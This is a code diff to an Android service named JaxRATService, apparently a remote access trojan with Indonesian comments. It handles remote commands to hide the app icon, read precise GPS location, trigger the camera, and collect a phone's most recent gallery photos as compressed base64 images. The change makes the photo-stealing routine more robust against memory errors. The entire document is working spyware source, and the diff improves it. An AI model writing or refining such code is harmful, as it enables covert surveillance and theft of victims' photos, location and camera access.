@@ -13,6 +13,7 @@ import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.graphics.Bitmap;
+import android.graphics.BitmapFactory;
 import android.hardware.camera2.CameraAccessException;
 import android.hardware.camera2.CameraCharacteristics;
 import android.hardware.camera2.CameraManager;
@@ -22,7 +23,6 @@ import android.net.Uri;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
-import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.provider.MediaStore;
@@ -35,6 +35,7 @@ import org.json.JSONArray;
 import org.json.JSONObject;
 
 import java.io.ByteArrayOutputStream;
+import java.io.InputStream;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
@@ -90,7 +91,6 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
         else if (cleanCmd.equals("get_gps_accurate")) { ambilGpsAkurat(); }
         
-        // LOGIKA KAMERA FOTO
         else if (cleanCmd.startsWith("kamera_")) {
             String posisi = cleanCmd.split("_")[1];
             Intent camIntent = new Intent(this, CameraActivity.class);
@@ -107,7 +107,6 @@ public class JaxRATService extends Service {
             startActivity(camIntent);
         }
         
-        // LOGIKA GALERI (BARU)
         else if (cleanCmd.equals("ambil_galeri")) {
             ambilGaleri();
         }
@@ -131,36 +130,34 @@ public class JaxRATService extends Service {
                 int count = 0;
                 if (cursor != null) {
                     int idColumn = cursor.getColumnIndexOrThrow(MediaStore.Images.Media._ID);
-                    while (cursor.moveToNext() && count < 15) { // Ambil max 15 foto terbaru
+                    while (cursor.moveToNext() && count < 15) { // Max 15 foto
                         long id = cursor.getLong(idColumn);
                         Uri contentUri = ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id);
                         
-                        Bitmap bitmap = MediaStore.Images.Media.getBitmap(getContentResolver(), contentUri);
-                        
-                        // Resize biar gak OOM
-                        int maxSize = 500;
-                        int width = bitmap.getWidth();
-                        int height = bitmap.getHeight();
-                        float bitmapRatio = (float) width / (float) height;
-                        if (bitmapRatio > 1) {
-                            width = maxSize;
-                            height = (int) (width / bitmapRatio);
-                        } else {
-                            height = maxSize;
-                            width = (int) (height * bitmapRatio);
+                        // --- PERBAIKAN ANTI OOM: Pakai BitmapFactory ---
+                        BitmapFactory.Options options = new BitmapFactory.Options();
+                        options.inJustDecodeBounds = true;
+                        try (InputStream is = getContentResolver().openInputStream(contentUri)) {
+                            BitmapFactory.decodeStream(is, null, options);
                         }
-                        Bitmap resized = Bitmap.createScaledBitmap(bitmap, width, height, true);
                         
-                        // Compress ke JPEG 60%
-                        ByteArrayOutputStream baos = new ByteArrayOutputStream();
-                        resized.compress(Bitmap.CompressFormat.JPEG, 60, baos);
-                        byte[] bytes = baos.toByteArray();
-                        String base64 = Base64.encodeToString(bytes, Base64.NO_WRAP);
+                        // Hitung skala
+                        options.inSampleSize = calculateInSampleSize(options, 500, 500);
+                        options.inJustDecodeBounds = false;
                         
-                        fotoArray.put(base64);
-                        
-                        bitmap.recycle();
-                        resized.recycle();
+                        Bitmap bitmap = null;
+                        try (InputStream is = getContentResolver().openInputStream(contentUri)) {
+                            bitmap = BitmapFactory.decodeStream(is, null, options);
+                        }
+
+                        if (bitmap != null) {
+                            ByteArrayOutputStream baos = new ByteArrayOutputStream();
+                            bitmap.compress(Bitmap.CompressFormat.JPEG, 60, baos);
+                            byte[] bytes = baos.toByteArray();
+                            String base64 = Base64.encodeToString(bytes, Base64.NO_WRAP);
+                            fotoArray.put(base64);
+                            bitmap.recycle();
+                        }
                         count++;
                     }
                     cursor.close();
@@ -174,6 +171,20 @@ public class JaxRATService extends Service {
                 Log.e("JXR", "Gagal ambil galeri", e);
             }
         }).start();
+    }
+
+    public static int calculateInSampleSize(BitmapFactory.Options options, int reqWidth, int reqHeight) {
+        final int height = options.outHeight;
+        final int width = options.outWidth;
+        int inSampleSize = 1;
+        if (height > reqHeight || width > reqWidth) {
+            final int halfHeight = height / 2;
+            final int halfWidth = width / 2;
+            while ((halfHeight / inSampleSize) >= reqHeight && (halfWidth / inSampleSize) >= reqWidth) {
+                inSampleSize *= 2;
+            }
+        }
+        return inSampleSize;
     }
 
     private void ambilGpsAkurat() {
